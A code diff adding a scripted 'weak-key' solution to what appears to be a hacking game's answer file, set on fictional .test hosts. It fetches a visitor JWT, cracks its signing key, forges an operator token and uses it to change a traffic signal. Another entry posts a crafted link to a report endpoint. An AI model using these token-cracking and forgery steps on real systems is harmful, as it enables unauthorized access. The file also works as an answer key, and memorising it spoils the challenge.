@@ -67,6 +67,12 @@ export const solutions: Record<string, (game: Game) => void> = {
   letter: (g) => {
     run(g, 'curl -d "text=Look&link=http://desk.solonets.test/desk/phase?signal=J26%26phase=NS" http://desk.solonets.test/report');
   },
+  'weak-key': (g) => {
+    g.vars.V = JSON.parse(run(g, 'curl http://pass.solonets.test/visitor').split('\n\n')[1]).token;
+    g.vars.K = run(g, 'jwt crack $V').replace('key found: ', '');
+    run(g, `T=$(jwt sign '{"alg":"HS256","typ":"JWT"}' '{"role":"operator"}' $K)`);
+    run(g, `curl -H "Authorization: Bearer $T" -d '{"phase":"EW"}' http://pass.solonets.test/signals/J01`);
+  },
 };
 
 /** What to do on the road when lights are not all there is. Found by trying, kept because it works from most moments. */
